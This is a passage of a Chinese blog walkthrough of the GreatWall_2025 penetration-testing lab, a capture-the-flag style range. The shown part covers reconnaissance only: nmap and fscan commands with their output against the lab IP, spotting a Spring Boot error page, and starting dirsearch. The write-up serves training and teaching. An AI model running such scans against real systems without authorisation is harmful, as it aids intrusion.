+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796213442466-82d8bde4-bbba-496a-93dd-a308f77396bf.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796213659378-0c1a68fb-6668-4121-a495-45efb46214c9.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796214000767-221a58a1-af86-4cda-afce-6b6db3258705.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796214703289-ab68ec70-14a1-46b6-a744-1ada55974a0f.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796214897613-98130eab-f09c-4dfc-8afb-5a0b3fe19968.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796215186747-f16378a1-64cf-4d53-8527-9adf17b7e115.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796216292032-b4418a50-93c9-4018-ab06-6814cf3c4f6d.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796216379269-36724f9c-ff63-44bf-ae8e-bd15864d8ebd.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796216263285-9b7d66e3-def4-4cc3-b639-77bce3a64a88.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796216433012-2c2d185d-33e1-447b-8317-19e2f6cb6b5f.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796216491680-0c42c5ff-463d-48e4-82bf-e6dc2b79b634.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796216594839-567d27cf-5db1-41cd-b52a-5e35883414bd.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796217275549-d167c0b1-810f-4cbb-8cc1-b6357e628d6d.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796217458385-96476a7d-e8bf-40f1-a096-823d565277f0.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796217530677-c1fe436a-c6c5-41b8-83df-b07dd1bde38d.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796220418817-3f2c3575-7afd-4fe5-acc6-f4e302846667.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796220803390-01f10907-5c59-416b-a8a9-fcfa5ab8a8e1.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796221289504-990a32fc-b5fe-4e4f-b0bb-1bc9a3f2f1cb.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796221382176-3b3cb832-0f7a-4537-95ec-bc4595ab471e.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796221720244-1d5ac22b-9877-4d27-b61c-ba405bf7a5d8.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796221779522-4c7da7ef-e0a4-4ac4-a04a-04634bbb99b2.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796222586258-5a3977e1-3938-4059-975d-320fff1a6184.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796222939513-40f3d2b9-9073-4efd-aac5-936cd1cb97ed.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796223352512-f2cea570-b740-4b49-a33a-8eac7cb2ee92.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796223593863-5cd3066d-cf41-4f2c-aff9-d59a87114b6c.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796223610251-b724ec86-a0a2-4d8e-a4f7-c717676f0d2e.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795524410632-46eac6bd-deda-44c2-ba11-46769e862f7b.png">
+<meta property="article:published_time" content="2026-12-01T16:00:00.000Z">
+<meta property="article:modified_time" content="2026-12-02T15:18:19.930Z">
+<meta property="article:author" content="Meiyouqian">
+<meta property="article:tag" content="Crypto">
+<meta property="article:tag" content="Mobile">
+<meta property="article:tag" content="Web">
+<meta property="article:tag" content="渗透">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1794192278129-e9a04258-b7d6-4d25-8807-e04b76f067ca.png">
+  
+  
+    <meta name="referrer" content="no-referrer-when-downgrade">
+  
+  
+  <title>2025第五届京津冀蒙_长城杯_渗透部分—春秋云镜GreatWall_2025 - 玫幽倩的小博客</title>
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/twitter-bootstrap/4.6.1/css/bootstrap.min.css" />
+
+
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/github-markdown-css/4.0.0/github-markdown.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/hint.css/2.7.0/hint.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/fancybox/3.5.7/jquery.fancybox.min.css" />
+
+
+
+<!-- 主题依赖的图标库，不要自行修改 -->
+<!-- Do not modify the link that theme dependent icons -->
+
+<link rel="stylesheet" href="//at.alicdn.com/t/c/font_1749284_5i9bdhy70f8.css">
+
+
+
+<link rel="stylesheet" href="//at.alicdn.com/t/c/font_1736178_k526ubmyhba.css">
+
+
+<link  rel="stylesheet" href="/css/main.css" />
+
+
+  <link id="highlight-css" rel="stylesheet" href="/css/highlight.css" />
+  
+    <link id="highlight-css-dark" rel="stylesheet" href="/css/highlight-dark.css" />
+  
+
+
+
+  
+<link rel="stylesheet" href="https://cdn.bootcdn.net/ajax/libs/lxgw-wenkai-screen-webfont/1.7.0/style.min.css">
+<link rel="stylesheet" href="/css/scrollAnimation.css">
+<link rel="stylesheet" href="/css/mk.css">
+<link rel="stylesheet" href="/css/selection.css">
+<link rel="stylesheet" href="/css/glassBg.css">
+
+
+
+  <script id="fluid-configs">
+    var Fluid = window.Fluid || {};
+    Fluid.ctx = Object.assign({}, Fluid.ctx)
+    var CONFIG = {"hostname":"mei-you-qian.github.io","root":"/","version":"1.9.8","typing":{"enable":true,"typeSpeed":70,"cursorChar":"_","loop":false,"scope":[]},"anchorjs":{"enable":true,"element":"h1,h2,h3,h4,h5,h6","placement":"left","visible":"hover","icon":""},"progressbar":{"enable":true,"height_px":3,"color":"#29d","options":{"showSpinner":false,"trickleSpeed":100}},"code_language":{"enable":true,"default":"TEXT"},"copy_btn":true,"image_caption":{"enable":true},"image_zoom":{"enable":true,"img_url_replace":["",""]},"toc":{"enable":true,"placement":"right","headingSelector":"h1,h2,h3,h4,h5,h6","collapseDepth":0},"lazyload":{"enable":true,"loading_img":"/img/loading.gif","onlypost":false,"offset_factor":2},"web_analytics":{"enable":false,"follow_dnt":true,"baidu":null,"google":{"measurement_id":null},"tencent":{"sid":null,"cid":null},"leancloud":{"app_id":null,"app_key":null,"server_url":null,"path":"window.location.pathname","ignore_local":false},"umami":{"src":null,"website_id":null,"domains":null,"start_time":"2024-01-01T00:00:00.000Z","token":null,"api_server":null}},"search_path":"/local-search.xml","include_content_in_search":true};
+
+    if (CONFIG.web_analytics.follow_dnt) {
+      var dntVal = navigator.doNotTrack || window.doNotTrack || navigator.msDoNotTrack;
+      Fluid.ctx.dnt = dntVal && (dntVal.startsWith('1') || dntVal.startsWith('yes') || dntVal.startsWith('on'));
+    }
+  </script>
+  <script  src="/js/utils.js" ></script>
+  <script  src="/js/color-schema.js" ></script>
+  
+
+
+  
+<meta name="generator" content="Hexo 8.1.0"></head>
+
+
+<body><!-- hexo injector body_begin start --><div id="web_bg"></div><!-- hexo injector body_begin end -->
+  
+
+  <header>
+    
+
+<div class="header-inner" style="height: 70vh;">
+  <nav id="navbar" class="navbar fixed-top  navbar-expand-lg navbar-dark scrolling-navbar">
+  <div class="container">
+    <a class="navbar-brand" href="/">
+      <strong>玫幽倩</strong>
+    </a>
+
+    <button id="navbar-toggler-btn" class="navbar-toggler" type="button" data-toggle="collapse"
+            data-target="#navbarSupportedContent"
+            aria-controls="navbarSupportedContent" aria-expanded="false" aria-label="Toggle navigation">
+      <div class="animated-icon"><span></span><span></span><span></span></div>
+    </button>
+
+    <!-- Collapsible content -->
+    <div class="collapse navbar-collapse" id="navbarSupportedContent">
+      <ul class="navbar-nav ml-auto text-center">
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/" target="_self">
+                <i class="iconfont icon-home-fill"></i>
+                <span>首页</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/archives/" target="_self">
+                <i class="iconfont icon-archive-fill"></i>
+                <span>归档</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/categories/" target="_self">
+                <i class="iconfont icon-category-fill"></i>
+                <span>分类</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/tags/" target="_self">
+                <i class="iconfont icon-tags-fill"></i>
+                <span>标签</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/about/" target="_self">
+                <i class="iconfont icon-user-fill"></i>
+                <span>关于</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/links/" target="_self">
+                <i class="iconfont icon-link-fill"></i>
+                <span>友链</span>
+              </a>
+            </li>
+          
+        
+        
+          <li class="nav-item" id="search-btn">
+            <a class="nav-link" target="_self" href="javascript:;" data-toggle="modal" data-target="#modalSearch" aria-label="Search">
+              <i class="iconfont icon-search"></i>
+            </a>
+          </li>
+          
+        
+        
+          <li class="nav-item" id="color-toggle-btn">
+            <a class="nav-link" target="_self" href="javascript:;" aria-label="Color Toggle">
+              <i class="iconfont icon-dark" id="color-toggle-icon"></i>
+            </a>
+          </li>
+        
+      </ul>
+    </div>
+  </div>
+</nav>
+
+  
+
+<div id="banner" class="banner" parallax=true
+     style="background: url('/img/beijing.png') no-repeat center center; background-size: cover;">
+  <div class="full-bg-img">
+    <div class="mask flex-center" style="background-color: rgba(0, 0, 0, 0.3)">
+      <div class="banner-text text-center fade-in-up">
+        <div class="h2">
+          
+            <span id="subtitle" data-typed-text="2025第五届京津冀蒙_长城杯_渗透部分—春秋云镜GreatWall_2025"></span>
+          
+        </div>
+
+        
+          
+  <div class="mt-3">
+    
+    
+      <span class="post-meta">
+        <i class="iconfont icon-date-fill" aria-hidden="true"></i>
+        <time datetime="2026-12-02 00:00" pubdate>
+          2026年12月2日 凌晨
+        </time>
+      </span>
+    
+  </div>
+
+  <div class="mt-1">
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-chart"></i>
+        
+          11k 字
+        
+      </span>
+    
+
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-clock-fill"></i>
+        
+        
+        
+          92 分钟
+        
+      </span>
+    
+
+    
+    
+  </div>
+
+
+        
+      </div>
+
+      
+    </div>
+  </div>
+</div>
+
+</div>
+
+  </header>
+
+  <main>
+    
+      
+
+<div class="container-fluid nopadding-x">
+  <div class="row nomargin-x">
+    <div class="side-col d-none d-lg-block col-lg-2">
+      
+
+    </div>
+
+    <div class="col-lg-8 nopadding-x-md">
+      <div class="container nopadding-x-md" id="board-ctn">
+        <div id="board">
+          <article class="post-content mx-auto">
+            <h1 id="seo-header">2025第五届京津冀蒙_长城杯_渗透部分—春秋云镜GreatWall_2025</h1>
+            
+            
+              <div class="markdown-body">
+                
+                <!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1794192278129-e9a04258-b7d6-4d25-8807-e04b76f067ca.png" srcset="/img/loading.gif" lazyload></p>
+<p>买了春秋云镜一直不用似乎有点浪费吧，还是用一些看看</p>
+<p>到处逛了逛发现多维很有意思，什么都能玩一会儿</p>
+<p>于是就看见了这一套GreatWall2025，其实是去年的京津冀蒙的长城杯的渗透题，突然意识到这个应该是我第一个参加的CTF线下赛，可惜当年我什么都不会，完全没有做出来，被学长带飞了，现在再看看倒也别有一番感触</p>
+<p>（好多章啊</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795156379994-ed043754-7525-4210-afb6-5c9497c59ad6.png" srcset="/img/loading.gif" lazyload></p>
+<h2 id="靶标介绍："><a href="#靶标介绍：" class="headerlink" title="靶标介绍："></a>靶标介绍：</h2><!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796198798007-e749b7ba-fe05-4625-ae48-92944840ab32.png" srcset="/img/loading.gif" lazyload></p>
+<p>本场景以内网常见服务为基础，构造了一套办公网络环境，你现在作为一名渗透工程师，你的任务是通过信息收集、权限提升、横向移动、服务利用等内网渗透技术，逐步获取场景内的4个flag作为你的成就目标进行提交</p>
+<p>tag：内网渗透，APK，域渗透，信息搜集</p>
+<p>感觉都是很好玩的内容</p>
+<h2 id="flag1"><a href="#flag1" class="headerlink" title="flag1"></a>flag1</h2><h3 id="1，从ip到端口探测"><a href="#1，从ip到端口探测" class="headerlink" title="1，从ip到端口探测"></a>1，从ip到端口探测</h3><p>靶机开始就是给了这样子一个ip的路径，针对ip，先进行nmap探测端口开放情况</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs plain">nmap -Pn -p- --min-rate 5000 -T4 8.130.159.121<br>nmap -Pn -sC -sV -T4 8.130.159.121<br></code></pre></td></tr></table></figure>
+
+<p>第一个主要是快速的全端口发现</p>
+<p>-Pn是跳过主机发现，避免任何主机发现探测失败导致目标被标记为down</p>
+<p>-p-就是全部65535个端口</p>
+<p>然后–min-rate 5000就是要求每秒至少5000个，大幅压缩扫描时间</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br></pre></td><td class="code"><pre><code class="hljs plain">┌──(Meiyouqian㉿Mei-you-qian)-[~]-[master]                                                                      0ms  <br>└─$ nmap -Pn -p- --min-rate 5000 -T4 8.130.159.121<br>Starting Nmap 7.95 ( https://nmap.org ) at 2026-11-26 13:50 中国标准时间<br>Nmap scan report for 8.130.159.121<br>Host is up (0.041s latency).<br>Not shown: 65525 closed tcp ports (reset)<br>PORT      STATE    SERVICE<br>22/tcp    open     ssh<br>80/tcp    open     http<br>135/tcp   filtered msrpc<br>139/tcp   filtered netbios-ssn<br>445/tcp   filtered microsoft-ds<br>3389/tcp  filtered ms-wbt-server<br>5800/tcp  filtered vnc-http<br>5900/tcp  filtered vnc<br>8080/tcp  open     http-proxy<br>11434/tcp filtered unknown<br><br>Nmap done: 1 IP address (1 host up) scanned in 18.32 seconds<br></code></pre></td></tr></table></figure>
+
+<p>可以看到这边已经发现这个ip开放了8个端口，其中的一些service也列出来了，不过其实open的就只有3个端口</p>
+<p>剩下的端口都是被filtered的状态，即被防火墙拦住了，我们当前无法直接交互</p>
+<p>第二个就是有针对性的深度探测了，主要是做指纹识别，也可以把第一个找到的直接-p写在后边</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795672326225-f8a221bc-e780-47ed-9bfb-8afef9ca86b2.png" srcset="/img/loading.gif" lazyload></p>
+<p>这边没有写就是对默认的1000个做深度扫描</p>
+<p>当然也可以选择fscan进行扫描</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br></pre></td><td class="code"><pre><code class="hljs plain">┌──(Meiyouqian㉿Mei-you-qian)-[G:/Penetration/tools/fscan]                                                    5m 42s  <br>└─$ fscan -h 8.130.159.121 -nobr<br>└─$<br>   ___                              _<br>  / _ \     ___  ___ _ __ __ _  ___| | __<br> / /_\/____/ __|/ __| &#x27;__/ _` |/ __| |/ /<br>/ /_\\_____\__ \ (__| | | (_| | (__|   &lt;<br>\____/     |___/\___|_|  \__,_|\___|_|\_\<br>                     fscan version: 1.8.4<br>start infoscan<br>8.130.159.121:80 open<br>8.130.159.121:8080 open<br>8.130.159.121:22 open<br>[*] alive ports len is: 3<br>start vulscan<br>[*] WebTitle http://8.130.159.121       code:200 len:10032  title:政务服务平台 - 门户与办事大厅<br>已完成 3/3<br>[*] 扫描结束,耗时: 23.7985686s<br></code></pre></td></tr></table></figure>
+
+<p>这边-nobr可以禁止弱口令爆破，然后fscan也是只对于一些常见的端口进行探测，不过fscan有的时候也会进行一些CVE的嗅探，有的时候可以直接找到值得利用的CVE，不过这边没有</p>
+<p>看完大概可以发现现在重点要看的也就是22、80和8080三个端口</p>
+<h3 id="2，寻找漏洞点"><a href="#2，寻找漏洞点" class="headerlink" title="2，寻找漏洞点"></a>2，寻找漏洞点</h3><p>22很明显就是ssh服务，我们没有账密，暂时不予考虑</p>
+<p>80端口我们访问看看<a target="_blank" rel="noopener" href="http://8.130.159.121/">http://8.130.159.121</a></p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795763856763-654c6628-cfa1-4e31-b0ec-18e2f32d7de4.png" srcset="/img/loading.gif" lazyload></p>
+<p>可以看到80端口是一个政务服务平台，不过没什么东西，没有很值得利用的漏洞点</p>
+<p>功能点很少，我们先放着，看看8080端口</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795763877126-cf9fa100-6745-4c37-843e-06f00f871a78.png" srcset="/img/loading.gif" lazyload></p>
+<p>发现8080的根路径打开是这样一片Whitelabel Error Page，status&#x3D;500</p>
+<p>这是Spring Boot的默认报错页，应用没有配置自己的错误视图时就会回退到它，所以8080肯定是一个Spring Boot应用 </p>
+<p>继续对此嗅探</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">dirsearch -u http://8.130.159.121:8080/<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
